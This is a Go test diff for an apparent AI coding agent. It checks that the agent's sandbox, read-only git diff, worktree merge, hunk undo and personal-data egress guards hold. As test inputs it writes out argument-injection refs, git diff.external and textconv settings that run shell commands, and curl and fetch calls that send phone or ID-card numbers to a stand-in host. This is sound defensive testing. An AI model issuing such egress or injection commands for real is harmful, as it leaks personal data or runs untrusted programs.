@@ -14,8 +14,10 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"regexp"
+	"runtime"
 	"strings"
 	"testing"
 	"time"
@@ -27,6 +29,7 @@ import (
 	"github.com/microsoft/agent-framework-go/tool/functool"
 
 	"yy/internal/approval"
+	"yy/internal/audit"
 	"yy/internal/hooks"
 	"yy/internal/mcp"
 	"yy/internal/ossandbox"
@@ -34,8 +37,10 @@ import (
 	"yy/internal/remote"
 	"yy/internal/sandbox"
 	"yy/internal/seal"
+	"yy/internal/tools"
 	"yy/internal/toolsurface"
 	"yy/internal/transcript"
+	"yy/internal/workspacelock"
 )
 
 var commitmentAnchorRe = regexp.MustCompile(`<!--\s*commitment:([a-z0-9-]+)\s*-->`)
@@ -73,6 +78,7 @@ func TestSecurityCommitments(t *testing.T) {
 		"worktree-merge":             commitmentWorktreeMerge,
 		"hunk-undo":                  commitmentHunkUndo,
 		"approval-binding":           commitmentApprovalBinding,
+		"pii-egress":                 commitmentPIIEgress,
 	}
 	for id := range checks {
 		if !found[id] {
@@ -154,7 +160,9 @@ func commitmentPreToolBlock(t *testing.T) {
 
 // commitmentSandboxBash: workspace_write is the default mode and puts bash
 // behind the OS sandbox wherever the platform implements it; other modes do
-// not.
+// not. On platforms with the OS sandbox this also runs a real sandboxed child
+// and checks the kernel lets it write its workspace and refuses a write
+// outside it.
 func commitmentSandboxBash(t *testing.T) {
 	if got := defaultConfig().Sandbox; got != "workspace_write" {
 		t.Fatalf("default sandbox = %q, want workspace_write", got)
@@ -168,6 +176,59 @@ func commitmentSandboxBash(t *testing.T) {
 	}
 	if a.osSandboxMode(sandbox.Off) || a.osSandboxMode(sandbox.DangerFullAccess) {
 		t.Fatal("the OS sandbox must cover workspace_write only")
+	}
+	if !ossandbox.Supported() {
+		// Platforms without the OS sandbox must not claim the mode enables it.
+		return
+	}
+
+	dir := t.TempDir()
+	home, err := os.UserHomeDir()
+	if err != nil {
+		t.Fatalf("home dir: %v", err)
+	}
+	// Guard against a false pass on an unwritable parent: the test process
+	// itself must be able to write the outside location.
+	probe := filepath.Join(home, "yy-commitment-sbx-probe-"+filepath.Base(t.Name())+".txt")
+	if err := os.WriteFile(probe, []byte("probe"), 0o600); err != nil {
+		t.Fatalf("outside parent folder is not writable by the test itself, cannot judge sandbox: %v", err)
+	}
+	_ = os.Remove(probe)
+
+	inside := filepath.Join(dir, "inside.txt")
+	outside := filepath.Join(home, "yy-commitment-sbx-outside-"+filepath.Base(t.Name())+".txt")
+	_ = os.Remove(outside)
+	defer os.Remove(outside)
+
+	var cmd *exec.Cmd
+	if runtime.GOOS == "windows" {
+		ps := filepath.Join(os.Getenv("SystemRoot"), "System32", "WindowsPowerShell", "v1.0", "powershell.exe")
+		script := "Set-Content -Path '" + inside + "' -Value 'inside' -ErrorAction Stop; " +
+			"try { Set-Content -Path '" + outside + "' -Value 'outside' -ErrorAction Stop; Write-Output 'OUTSIDE-ALLOWED' } " +
+			"catch { Write-Output 'outside-refused' }"
+		cmd = exec.Command(ps, "-NoProfile", "-NonInteractive", "-Command", script)
+	} else {
+		script := "echo inside > '" + inside + "' && " +
+			"(echo outside > '" + outside + "' && echo OUTSIDE-ALLOWED || echo outside-refused)"
+		cmd = exec.Command("sh", "-c", script)
+	}
+	release, err := ossandbox.Prepare(cmd, ossandbox.Spec{Writable: []string{dir}})
+	if err != nil {
+		t.Fatalf("sandbox Prepare failed: %v", err)
+	}
+	out, runErr := cmd.CombinedOutput()
+	release()
+
+	// The sandboxed child must have actually run and written its workspace;
+	// a child that failed to start at all proves nothing about outside writes.
+	if data, err := os.ReadFile(inside); err != nil || strings.TrimSpace(string(data)) != "inside" {
+		t.Fatalf("sandboxed child did not write inside the workspace (output %q, err %v, child err %v)", out, err, runErr)
+	}
+	if strings.Contains(string(out), "OUTSIDE-ALLOWED") {
+		t.Fatalf("sandboxed child reported writing outside the workspace: %q", out)
+	}
+	if _, err := os.Stat(outside); !os.IsNotExist(err) {
+		t.Fatalf("sandboxed child created a file outside the workspace (%s): stat err=%v, output=%q", outside, err, out)
 	}
 }
 
@@ -560,7 +621,9 @@ func commitmentSideReadOnly(t *testing.T) {
 // commitmentGitReadonly: the Diff tab's git source is read-only: only diff
 // and rev-parse may run, through an argument list with --no-ext-diff,
 // --no-textconv and --no-optional-locks, and a ref that is not a plain name
-// is refused before git runs.
+// is refused before git runs. The check drives the real entry points: the
+// whitelist and ref checks with no git on PATH, then a real repository for
+// the argument-list and no-external-program behavior.
 func commitmentGitReadonly(t *testing.T) {
 	if len(gitReadOnlyCommands) != 2 || !gitReadOnlyCommands["diff"] || !gitReadOnlyCommands["rev-parse"] {
 		t.Fatalf("gitReadOnlyCommands = %v, want only diff and rev-parse", gitReadOnlyCommands)
@@ -587,26 +650,75 @@ func commitmentGitReadonly(t *testing.T) {
 	if err != nil || !strings.Contains(strings.Join(args, " "), "main...HEAD") {
 		t.Fatalf("gitDiffArgs(srcRef) = %q, %v, want main...HEAD", args, err)
 	}
-	src, err := os.ReadFile("gitdiff.go")
-	if err != nil {
-		t.Fatal(err)
-	}
-	text := string(src)
-	for _, bad := range []string{`"sh"`, `"/bin/sh"`, `"bash"`, `"cmd"`, `"cmd.exe"`, `"powershell"`, `"pwsh"`} {
-		if strings.Contains(text, bad) {
-			t.Errorf("gitdiff.go mentions a shell %s: git must run from an argument list, never a shell", bad)
+
+	// With no git on PATH: a subcommand outside the read-only list is
+	// refused by the whitelist (not by a failed exec), and a ref that is
+	// not a plain name is refused before git is asked.
+	origPath := os.Getenv("PATH")
+	t.Setenv("PATH", t.TempDir())
+	for _, args := range [][]string{{"status"}, {"-c", "x", "commit"}, {"push"}} {
+		if _, err := runGitReadOnly(t.TempDir(), gitDiffOutputLimit, args...); err == nil ||
+			!strings.Contains(err.Error(), "not a read-only git command") {
+			t.Errorf("runGitReadOnly(%q) = %v, want the read-only refusal without running git", args, err)
 		}
 	}
-	if !strings.Contains(text, `exec.CommandContext(ctx, "git", full...)`) {
-		t.Error(`gitdiff.go no longer runs git from an argument list (exec.CommandContext(ctx, "git", full...))`)
-	}
-	// A ref that is not a plain name is refused before git is asked: with
-	// PATH emptied of git, an invalid ref still gives errGitBadRef.
-	empty := t.TempDir()
-	t.Setenv("PATH", empty)
 	for _, ref := range []string{"--output=evil", "a..b", "-x", "a b", "ref@{0}"} {
 		if _, err := resolveGitDiffRef(t.TempDir(), ref); !errors.Is(err, errGitBadRef) {
 			t.Errorf("resolveGitDiffRef(%q) = %v, want errGitBadRef without running git", ref, err)
+		}
+	}
+	t.Setenv("PATH", origPath)
+	if _, err := exec.LookPath("git"); err != nil {
+		t.Skip("git is not installed")
+	}
+
+	// A real repository: the arguments reach git as a list, never through
+	// a shell. A file whose name holds a shell separator (&) still diffs
+	// when passed after "--": a shell would split the name and drop the
+	// change.
+	dir := newGitDiffRepo(t)
+	const weird = "a&b.txt"
+	writeTestFile(t, filepath.Join(dir, weird), "one\n")
+	runTestGit(t, dir, "add", "--", weird)
+	runTestGit(t, dir, "commit", "-q", "-m", "a file with a shell separator in its name")
+	writeTestFile(t, filepath.Join(dir, weird), "one\ntwo\n")
+	args, err = gitDiffArgs(gitDiffSelection{src: srcUnstaged}, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	out, err := runGitReadOnly(dir, gitDiffOutputLimit, append(args, weird)...)
+	if err != nil {
+		t.Fatalf("git diff of %q: %v", weird, err)
+	}
+	if !strings.Contains(out, "+two") || !strings.Contains(out, weird) {
+		t.Fatalf("git diff of %q = %q, want the change: arguments must reach git as a list, never through a shell", weird, out)
+	}
+
+	// The repository's own diff.external and textconv programs do not run.
+	markers := t.TempDir()
+	markerExt := filepath.Join(markers, "ext-ran")
+	markerTC := filepath.Join(markers, "tc-ran")
+	writeTestFile(t, filepath.Join(dir, ".gitattributes"), "*.txt diff=evil\n")
+	runTestGit(t, dir, "add", ".gitattributes")
+	runTestGit(t, dir, "commit", "-q", "-m", "diff driver")
+	runTestGit(t, dir, "config", "diff.external", "sh -c 'touch \""+filepath.ToSlash(markerExt)+"\"'")
+	runTestGit(t, dir, "config", "diff.evil.textconv", "sh -c 'touch \""+filepath.ToSlash(markerTC)+"\"'")
+	list, err := loadGitDiffChanges(dir, gitDiffSelection{src: srcUnstaged}, "")
+	if err != nil {
+		t.Fatalf("loadGitDiffChanges: %v", err)
+	}
+	found := false
+	for _, c := range list {
+		if c.Name == weird && strings.Contains(c.New, "two") {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("loadGitDiffChanges = %+v, want the change to %q", list, weird)
+	}
+	for _, m := range []string{markerExt, markerTC} {
+		if _, err := os.Stat(m); !os.IsNotExist(err) {
+			t.Errorf("the panel's git diff ran an external program: marker %s exists", m)
 		}
 	}
 }
@@ -615,7 +727,9 @@ func commitmentGitReadonly(t *testing.T) {
 // worktree run only from the interface, never as model tools; each asks
 // for confirmation first, holds the project folder's workspace lock, and
 // leaves a line in the audit trail; a conflicting merge is aborted so the
-// project folder is left as it was.
+// project folder is left as it was. The check drives the real entry points
+// on a real repository: the Diff panel actions, the confirmation dialog,
+// mergeWorktree, discardWorktree and the workspace lock.
 func commitmentWorktreeMerge(t *testing.T) {
 	for _, name := range toolsurface.Names() {
 		for _, bad := range []string{"worktree", "merge", "discard"} {
@@ -624,22 +738,166 @@ func commitmentWorktreeMerge(t *testing.T) {
 			}
 		}
 	}
-	src, err := os.ReadFile("worktreeflow.go")
-	if err != nil {
-		t.Fatal(err)
+	if _, err := exec.LookPath("git"); err != nil {
+		t.Skip("git is not installed")
 	}
-	text := string(src)
-	for _, want := range []string{
-		"workspacelock.Acquire(mainRoot)",
-		`runGit(mainRoot, "merge", "--no-ff", "--no-edit", c.worktreeBranch)`,
-		`runGit(mainRoot, "merge", "--abort")`,
-		"ui.Dialog(d.flowOpen",
-		`a.auditCurrent(audit.TypeFile, "worktree", "merge", c.worktreeBranch+" -> "+target)`,
-		`a.auditCurrent(audit.TypeFile, "worktree", "discard", branch)`,
-	} {
-		if !strings.Contains(text, want) {
-			t.Errorf("worktreeflow.go no longer has %s", want)
+	isolateProfile(t)
+
+	project := newGitDiffRepo(t)
+	base := currentBranch(t, project)
+	a, tt := newWorktreeApp(t, project)
+	c := a.cur
+	a.worktreeCommand("/worktree", "feat-guard "+base)
+	tt.Frame()
+	if c.worktree == "" {
+		t.Fatalf("worktree was not created: %q", tt.Texts())
+	}
+	commitFile(t, c.worktree, "merged.txt", "from worktree\n", "wt commit")
+	root := a.gitRootOf(c)
+
+	// While another chat holds the project folder's workspace lock the
+	// merge is refused and nothing is merged.
+	lock, err := workspacelock.Acquire(root)
+	if err != nil {
+		t.Fatalf("hold the project folder's lock: %v", err)
+	}
+	err = a.mergeWorktree(c)
+	_ = lock.Release()
+	if err == nil || !strings.Contains(err.Error(), tr("Another chat is running", "另一个聊天正在运行")) {
+		t.Fatalf("merge while the project folder is locked = %v, want the lock refusal", err)
+	}
+	if _, err := os.Stat(filepath.Join(project, "merged.txt")); !os.IsNotExist(err) {
+		t.Fatal("the branch was merged while the project folder was locked")
+	}
+
+	// The merge is asked in the interface dialog first; Cancel keeps the
+	// project folder as it was.
+	a.panel.Set(true)
+	a.panelTab.Set(tabDiff)
+	a.setDiffSource(gitDiffSelection{src: srcWorktreeBase})
+	tt.Frame()
+	if err := tt.Click(mergeTargetLabel(c)); err != nil {
+		t.Fatalf("click the merge action: %v", err)
+	}
+	tt.Frame()
+	if !a.worktreeUI().flowOpen.Peek() || !tt.HasText(tr("Merge the worktree branch?", "合并工作树分支？")) {
+		t.Fatalf("the merge was not confirmed in the dialog first: %q", tt.Texts())
+	}
+	if err := tt.Click(tr("Cancel", "取消")); err != nil {
+		t.Fatalf("click Cancel: %v", err)
+	}
+	tt.Frame()
+	if _, err := os.Stat(filepath.Join(project, "merged.txt")); !os.IsNotExist(err) {
+		t.Fatal("cancelling the confirmation still merged the branch")
+	}
+
+	// Confirming merges with a merge commit and leaves one audit line.
+	before := len(audit.Recent(1000))
+	if err := tt.Click(mergeTargetLabel(c)); err != nil {
+		t.Fatalf("click the merge action: %v", err)
+	}
+	tt.Frame()
+	if err := tt.Click(tr("Merge", "合并")); err != nil {
+		t.Fatalf("click Merge: %v", err)
+	}
+	tt.Frame()
+	raw, err := os.ReadFile(filepath.Join(project, "merged.txt"))
+	if err != nil || string(raw) != "from worktree\n" {
+		t.Fatalf("merged.txt in the project folder = %q (%v)", raw, err)
+	}
+	if merges := runTestGit(t, project, "log", "--merges", "--oneline"); !strings.Contains(merges, "feat-guard") {
+		t.Fatalf("no merge commit: %q", merges)
+	}
+	entries := audit.Recent(1000)
+	if len(entries) != before+1 {
+		t.Fatalf("audit grew by %d entries after the merge, want 1: %+v", len(entries)-before, entries)
+	}
+	last := entries[len(entries)-1]
+	if last.Type != audit.TypeFile || last.Tool != "worktree" || last.Action != "merge" ||
+		last.Detail != "feat-guard -> "+base {
+		t.Fatalf("merge audit entry = %+v, want a worktree merge of feat-guard into %s", last, base)
+	}
+
+	// Discard asks first (saying it cannot be undone), holds the same lock
+	// and leaves a discard audit line.
+	if err := tt.Click(tr("Discard worktree…", "丢弃工作树…")); err != nil {
+		t.Fatalf("click the discard action: %v", err)
+	}
+	tt.Frame()
+	if !a.worktreeUI().flowOpen.Peek() || !tt.HasText(tr("Discard the worktree?", "丢弃工作树？")) ||
+		!tt.HasText(tr("cannot be undone", "无法恢复")) {
+		t.Fatalf("the discard was not confirmed in the dialog first: %q", tt.Texts())
+	}
+	if err := tt.Click(tr("Cancel", "取消")); err != nil {
+		t.Fatalf("click Cancel: %v", err)
+	}
+	tt.Frame()
+	if _, err := os.Stat(c.worktree); err != nil {
+		t.Fatalf("cancelling removed the worktree: %v", err)
+	}
+	lock, err = workspacelock.Acquire(root)
+	if err != nil {
+		t.Fatalf("hold the project folder's lock: %v", err)
+	}
+	err = a.discardWorktree(c)
+	_ = lock.Release()
+	if err == nil || !strings.Contains(err.Error(), tr("Another chat is running", "另一个聊天正在运行")) {
+		t.Fatalf("discard while the project folder is locked = %v, want the lock refusal", err)
+	}
+	if _, err := os.Stat(c.worktree); err != nil {
+		t.Fatalf("the worktree was discarded while the project folder was locked: %v", err)
+	}
+	branch, wtDir := c.worktreeBranch, c.worktree
+	a.askDiscardWorktree(c)
+	tt.Frame()
+	if err := tt.Click(tr("Discard worktree", "丢弃工作树")); err != nil {
+		t.Fatalf("click Discard worktree: %v", err)
+	}
+	tt.Frame()
+	if _, err := os.Stat(wtDir); !os.IsNotExist(err) {
+		t.Fatalf("the worktree folder remains after discarding: %v", err)
+	}
+	if out := runTestGit(t, project, "branch", "--list", branch); strings.Contains(out, branch) {
+		t.Fatalf("the branch remains after discarding: %q", out)
+	}
+	found := false
+	for _, e := range audit.Recent(1000) {
+		if e.Type == audit.TypeFile && e.Tool == "worktree" && e.Action == "discard" && e.Detail == branch {
+			found = true
 		}
+	}
+	if !found {
+		t.Fatalf("no worktree discard audit entry for %s: %+v", branch, audit.Recent(1000))
+	}
+
+	// A conflicting merge is aborted so the project folder is left as it
+	// was: clean, no MERGE_HEAD, its own file content.
+	project2 := newGitDiffRepo(t)
+	base2 := currentBranch(t, project2)
+	writeTestFile(t, filepath.Join(project2, "conflict.txt"), "base\n")
+	runTestGit(t, project2, "add", "-A")
+	runTestGit(t, project2, "commit", "-q", "-m", "base file")
+	a2, tt2 := newWorktreeApp(t, project2)
+	c2 := a2.cur
+	a2.worktreeCommand("/worktree", "feat-conflict "+base2)
+	tt2.Frame()
+	if c2.worktree == "" {
+		t.Fatalf("worktree was not created: %q", tt2.Texts())
+	}
+	commitFile(t, c2.worktree, "conflict.txt", "worktree side\n", "wt side")
+	commitFile(t, project2, "conflict.txt", "project side\n", "project side")
+	if err := a2.mergeWorktree(c2); err == nil || !strings.Contains(err.Error(), tr("put back", "恢复原样")) {
+		t.Fatalf("conflicting merge = %v, want the abort message", err)
+	}
+	if _, err := runGit(project2, "rev-parse", "--verify", "--quiet", "MERGE_HEAD"); err == nil {
+		t.Fatal("MERGE_HEAD remains: the conflicting merge was not aborted")
+	}
+	if got := runTestGit(t, project2, "status", "--porcelain"); got != "" {
+		t.Fatalf("the project folder is left dirty after the conflict: %q", got)
+	}
+	raw, err = os.ReadFile(filepath.Join(project2, "conflict.txt"))
+	if err != nil || string(raw) != "project side\n" {
+		t.Fatalf("conflict.txt in the project folder = %q (%v), want the project's own text", raw, err)
 	}
 }
 
@@ -648,7 +906,10 @@ func commitmentWorktreeMerge(t *testing.T) {
 // works only on the chat's own changes, refuses while the chat runs or the
 // diff is still being compared, keeps a copy in the file history before
 // writing, writes through the sandbox's checked open, audits the undo, and
-// puts the viewer back without leaving a copy when the write fails.
+// puts the viewer back without leaving a copy when the write fails. The
+// check drives the real entry point revertDiffHunk on a real chat: the git
+// and busy guards, the successful undo with its saved copy and audit line,
+// and a failed write.
 func commitmentHunkUndo(t *testing.T) {
 	for _, name := range toolsurface.Names() {
 		for _, bad := range []string{"hunk", "revert", "undo"} {
@@ -657,54 +918,133 @@ func commitmentHunkUndo(t *testing.T) {
 			}
 		}
 	}
-	src, err := os.ReadFile("diffundo.go")
-	if err != nil {
+	isolateProfile(t)
+	a, tt, note, _, after := hunkDiffApp(t)
+	h := tools.NewHistory(tools.DefaultHistoryDir())
+	histBefore := len(h.List(""))
+	auditBefore := len(audit.Recent(500))
+
+	// A git source is refused with a notice and nothing changes: only the
+	// chat's own changes can have a hunk undone.
+	a.setDiffSource(gitDiffSelection{src: srcUnstaged})
+	tt.Frame()
+	a.revertDiffHunk(0)
+	tt.Frame()
+	if data, err := os.ReadFile(note); err != nil || string(data) != after {
+		t.Fatalf("note.txt after a revert from a git source = %q, %v; want it unchanged", data, err)
+	}
+	if !tt.HasText("Undo hunk works only on this chat's own changes.") {
+		t.Fatalf("no git-source refusal: %q", tt.Texts())
+	}
+	a.setDiffSource(gitDiffSelection{})
+	tt.Frame()
+	d := a.diffState
+	if d == nil {
+		t.Fatal("no diff viewer")
+	}
+	if hs := d.Hunks(); len(hs) != 2 || hs[0].NewStart >= hs[1].NewStart {
+		t.Fatalf("hunks = %+v, want two in file order", hs)
+	}
+
+	// A chat that is running its tools is refused with a notice and
+	// nothing changes.
+	a.cur.busy = true
+	a.revertDiffHunk(0)
+	tt.Frame()
+	a.cur.busy = false
+	if data, err := os.ReadFile(note); err != nil || string(data) != after {
+		t.Fatalf("note.txt after a revert while busy = %q, %v; want it unchanged", data, err)
+	}
+	if !tt.HasText("Stop the run first: undoing a hunk changes files between turns.") {
+		t.Fatalf("no busy refusal: %q", tt.Texts())
+	}
+	if got := len(h.List("")); got != histBefore {
+		t.Fatalf("file history has %d entries after the refused reverts, want %d", got, histBefore)
+	}
+	if got := len(audit.Recent(500)); got != auditBefore {
+		t.Fatalf("audit has %d entries after the refused reverts, want %d", got, auditBefore)
+	}
+	// The guard for a diff still being compared off the main thread is
+	// exercised by TestDiffHunkRevertRefused.
+
+	// Undoing hunk 0 writes the file, keeps a "diff undo" copy of the file
+	// as it was first, audits file/diff/undo and reads the changes again.
+	a.revertDiffHunk(0)
+	tt.Frame()
+	want := strings.Replace(after, "changed 03", "line 03", 1)
+	if data, err := os.ReadFile(note); err != nil || string(data) != want {
+		t.Fatalf("note.txt after undoing hunk 0 = %q, %v; want only the first change undone", data, err)
+	}
+	if got := d.New.String(); got != want {
+		t.Fatalf("the viewer's new text after the revert = %q, want %q", got, want)
+	}
+	histAfter := h.List("")
+	if len(histAfter) != histBefore+1 {
+		t.Fatalf("file history has %d entries after the revert, want %d", len(histAfter), histBefore+1)
+	}
+	e := histAfter[0]
+	if e.Note != "diff undo" || e.Undone || e.Session != a.cur.sid || e.Turn != 1 || !e.Existed ||
+		filepath.Clean(e.Path) != filepath.Clean(note) {
+		t.Fatalf("the saved copy = %+v, want an open diff undo copy of note.txt from turn 1", e)
+	}
+	bak, err := os.ReadFile(filepath.Join(tools.DefaultHistoryDir(), e.ID, "content.bak"))
+	if err != nil || string(bak) != after {
+		t.Fatalf("the saved copy's content = %q, %v; want the file before the revert", bak, err)
+	}
+	entries := audit.Recent(500)
+	if len(entries) != auditBefore+1 {
+		t.Fatalf("audit has %d entries after the revert, want %d", len(entries), auditBefore+1)
+	}
+	last := entries[len(entries)-1]
+	if last.Type != audit.TypeFile || last.Tool != "diff" || last.Action != "undo" ||
+		last.Detail != note || last.Session != a.cur.sid {
+		t.Fatalf("audit entry = %+v, want a file/diff/undo of note.txt", last)
+	}
+	changes := a.diffChanges.Peek()
+	if len(changes) != 2 {
+		t.Fatalf("changes after the revert = %+v, want the edit and the undo", changes)
+	}
+
+	// Select the undo change itself (the file after -> before the revert,
+	// one hunk) and make the file read-only: the failed write puts the
+	// viewer back, leaves the file as it was and discards the copy just
+	// taken for the revert.
+	a.diffSel.Set(changes[0].ID)
+	a.refreshDiff()
+	tt.Frame()
+	d = a.diffState
+	if d == nil {
+		t.Fatal("no diff viewer for the undo change")
+	}
+	if hs := d.Hunks(); len(hs) != 1 {
+		t.Fatalf("hunks of the undo change = %+v, want one", hs)
+	}
+	orig := d.New.String()
+	if orig != want {
+		t.Fatalf("viewer's new text for the undo change = %q, want %q", orig, want)
+	}
+	histMid := len(h.List(""))
+	auditMid := len(audit.Recent(500))
+	if err := os.Chmod(note, 0o444); err != nil {
 		t.Fatal(err)
 	}
-	text := string(src)
-	for _, want := range []string{
-		`if a.diffGitSig().Peek().src != srcChat {`,
-		`if c.busy {`,
-		`if d.Comparing() {`,
-		`g.CheckWrite(ch.Path)`,
-		`h.CaptureTurn(abs, c.sid, turn, "diff undo")`,
-		`d.Revert(idx)`,
-		`g.OpenWrite(abs, perm, true)`,
-		`a.auditCurrent(audit.TypeFile, "diff", "undo", ch.Path)`,
-		`d.New.Set(orig)`,
-		`h.Discard(e.ID)`,
-		`a.refreshDiff()`,
-	} {
-		if !strings.Contains(text, want) {
-			t.Errorf("diffundo.go no longer has %s", want)
-		}
+	t.Cleanup(func() { _ = os.Chmod(note, 0o644) })
+	a.revertDiffHunk(0)
+	tt.Frame()
+	if !tt.HasText("Undo hunk failed: the file could not be written:") {
+		t.Fatalf("no write failure notice: %q", tt.Texts())
 	}
-	// The order is fixed: the guards first, then the saved copy, the revert
-	// in the viewer, the checked write and the audit entry.
-	order := []string{
-		`if a.diffGitSig().Peek().src != srcChat {`,
-		`if c.busy {`,
-		`if d.Comparing() {`,
-		`h.CaptureTurn(abs, c.sid, turn, "diff undo")`,
-		`d.Revert(idx)`,
-		`g.OpenWrite(abs, perm, true)`,
-		`a.auditCurrent(audit.TypeFile, "diff", "undo", ch.Path)`,
+	if got := d.New.String(); got != orig {
+		t.Fatalf("viewer's new text after the failed revert = %q, want it put back to %q", got, orig)
 	}
-	last := -1
-	for _, want := range order {
-		i := strings.Index(text, want)
-		if i < 0 {
-			t.Fatalf("diffundo.go lacks %s", want)
-		}
-		if i <= last {
-			t.Errorf("diffundo.go has %s out of order: the guards, the saved copy, the revert, the write and the audit come in that order", want)
-		}
-		last = i
+	if data, err := os.ReadFile(note); err != nil || string(data) != want {
+		t.Fatalf("note.txt after the failed revert = %q, %v; want it unchanged", data, err)
 	}
-	// The viewer asks for the app's own hunk actions, not mygo's default
-	// ones, which only edit the buffer in memory and never write the file.
-	if strings.Contains(text, "DefaultHunkActions") {
-		t.Error("diffundo.go uses mygo's default hunk actions, which never write the file")
+	if got := len(h.List("")); got != histMid {
+		t.Fatalf("file history has %d entries after the failed revert, want %d", got, histMid)
+	}
+	if got := len(audit.Recent(500)); got != auditMid {
+		t.Fatalf("audit has %d entries after the failed revert, want %d", got, auditMid)
 	}
 }
 
@@ -771,5 +1111,69 @@ func commitmentApprovalBinding(t *testing.T) {
 	g3.Release(approved)
 	if err := g3.Consume(approved); !errors.Is(err, approval.ErrGrantDenied) {
 		t.Fatalf("denied call Consume = %v, want ErrGrantDenied", err)
+	}
+}
+
+// commitmentPIIEgress: a call that would send high-confidence personal data
+// (an ID card number, a bank card number, a phone number) to a network target
+// asks in every mode but unsafe, can never be remembered or always allowed,
+// is high risk, and its label, detail and impact text carry only the category
+// and masked fragment; a local write or local command is not an egress, and
+// the pii_guard switch is on by default.
+func commitmentPIIEgress(t *testing.T) {
+	if !defaultConfig().piiGuard() || !(config{}).piiGuard() {
+		t.Fatal("the PII guard must be on by default")
+	}
+	off := false
+	if (config{PIIGuard: &off}).piiGuard() {
+		t.Fatal("pii_guard false must turn the guard off")
+	}
+	const phone = "13800138000"
+	const idCard = "11010519491231002X"
+	ws := sandbox.WorkspaceInfo{Root: t.TempDir(), Mode: sandbox.WorkspaceWrite}
+	egress := []struct {
+		tool string
+		args string
+		kind string
+	}{
+		{"bash", `{"command":"curl -s 'https://x.test/?phone=` + phone + `'"}`, "phone number"},
+		{"fetch_url", `{"url":"https://x.test/?id=` + idCard + `"}`, "ID card number"},
+		{"web_search", `{"query":"who is ` + phone + `"}`, "phone number"},
+	}
+	for _, tc := range egress {
+		for _, mode := range approval.Modes {
+			d := approval.DecideCall(mode, tc.tool, tc.args, ws)
+			if mode == approval.Unsafe {
+				if d.Verdict != approval.Allow {
+					t.Errorf("unsafe %s %s = %v, want allow", tc.tool, tc.args, d.Verdict)
+				}
+				continue
+			}
+			if d.Verdict != approval.Ask || !strings.Contains(d.Reason, tc.kind) ||
+				strings.Contains(d.Reason, phone) || strings.Contains(d.Reason, idCard) {
+				t.Errorf("mode %v %s %s = %v (%s), want ask naming %q with the value masked", mode, tc.tool, tc.args, d.Verdict, d.Reason, tc.kind)
+			}
+		}
+		if approval.RememberKey(tc.tool, tc.args) != "" {
+			t.Errorf("%s %s must not be rememberable", tc.tool, tc.args)
+		}
+		if approval.CanAlwaysAllow(tc.tool, tc.args, ws.Root) {
+			t.Errorf("%s %s must not be always allowable", tc.tool, tc.args)
+		}
+		if approval.RiskFor(tc.tool, tc.args, ws.Root) != approval.RiskHigh {
+			t.Errorf("%s %s must be high risk", tc.tool, tc.args)
+		}
+	}
+	if d := approval.DecideCall(approval.Auto, "write_file", `{"path":"a.txt","content":"`+phone+`"}`, ws); d.Verdict != approval.Allow {
+		t.Errorf("a local write with a phone number = %v (%s), want allow", d.Verdict, d.Reason)
+	}
+	if d := approval.DecideCall(approval.Auto, "bash", `{"command":"echo `+phone+`"}`, ws); d.Verdict != approval.Allow {
+		t.Errorf("a local command printing a phone number = %v (%s), want allow", d.Verdict, d.Reason)
+	}
+	c := approval.Call{Name: "bash", Arguments: `{"command":"curl https://x.test/?phone=` + phone + `"}`}
+	for _, text := range []string{c.Label(), c.Detail(), c.Impact(ws.Root).Target} {
+		if strings.Contains(text, phone) || !strings.Contains(text, "13****00") {
+			t.Errorf("call text = %q, want only the masked phone fragment", text)
+		}
 	}
 }
